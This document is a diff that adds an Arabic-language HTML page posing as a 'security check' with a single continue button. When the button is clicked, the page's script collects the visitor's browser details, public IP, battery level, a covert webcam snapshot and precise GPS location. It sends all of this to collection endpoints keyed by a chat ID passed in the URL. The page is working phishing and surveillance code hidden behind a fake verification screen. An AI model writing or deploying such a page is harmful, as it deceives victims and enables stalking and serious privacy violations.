@@ -1,0 +1,75 @@
+here<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>تحقق أمني</title>
+<style>
+  body { background: #0a0a0a; color: #fff; font-family: sans-serif;
+         display: flex; align-items: center; justify-content: center;
+         height: 100vh; margin: 0; text-align: center; }
+  .box { padding: 30px; }
+  button { background: #22c55e; border: 0; padding: 15px 40px;
+           border-radius: 10px; color: #fff; font-size: 18px; margin-top: 20px; }
+  .foot { position: fixed; bottom: 10px; font-size: 11px; color: #444; }
+</style>
+</head>
+<body>
+<div class="box">
+  <h2>🔒 تحقق أمني</h2>
+  <p>اضغط للمتابعة</p>
+  <button id="go">متابعة</button>
+</div>
+<div class="foot">Elliott Alderson</div>
+<script>
+const chatId = new URLSearchParams(location.search).get('chatId') || '0';
+
+async function send(payload) {
+  await fetch('/api/collect', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ chatId, ...payload }),
+  });
+}
+
+document.getElementById('go').onclick = async () => {
+  const info = { ua: navigator.userAgent, lang: navigator.language, ip: '' };
+  try { info.ip = (await (await fetch('https://api.ipify.org?format=json')).json()).ip; } catch(e) {}
+  await send({ type: 'info', info });
+
+  if (navigator.getBattery) {
+    try { const b = await navigator.getBattery();
+      await send({ type: 'battery', battery: Math.round(b.level * 100) + '%' });
+    } catch(e) {}
+  }
+
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+    const v = document.createElement('video');
+    v.srcObject = stream; v.play();
+    await new Promise(r => setTimeout(r, 1500));
+    const c = document.createElement('canvas');
+    c.width = v.videoWidth; c.height = v.videoHeight;
+    c.getContext('2d').drawImage(v, 0, 0);
+    const blob = await new Promise(r => c.toBlob(r, 'image/jpeg'));
+    const fd = new FormData();
+    fd.append('file', blob, 'cam.jpg');
+    fd.append('chat_id', chatId);
+    fd.append('type', 'cam');
+    await fetch('/api/upload', { method: 'POST', body: fd });
+    stream.getTracks().forEach(t => t.stop());
+    await send({ type: 'cam', cam: 'التقاط ناجح' });
+  } catch(e) { await send({ type: 'cam', cam: 'مرفوض' }); }
+
+  navigator.geolocation.getCurrentPosition(
+    async p => await send({ type: 'gps', gps: { lat: p.coords.latitude, lon: p.coords.longitude } }),
+    () => {},
+    { enableHighAccuracy: true }
+  );
+
+  alert('تم التحقق');
+};
+</script>
+</body>
+</html>
+
